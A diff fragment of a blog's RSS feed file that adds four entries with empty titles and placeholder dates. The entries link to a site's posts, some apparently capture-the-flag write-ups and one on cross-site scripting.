+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/ultratech/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/ultratech/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeups/wonderland/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/wonderland/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/wwbuddy/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/wwbuddy/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/xss-2/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/xss-2/</guid>
+      
+      <description></description>
       
     </item>
     
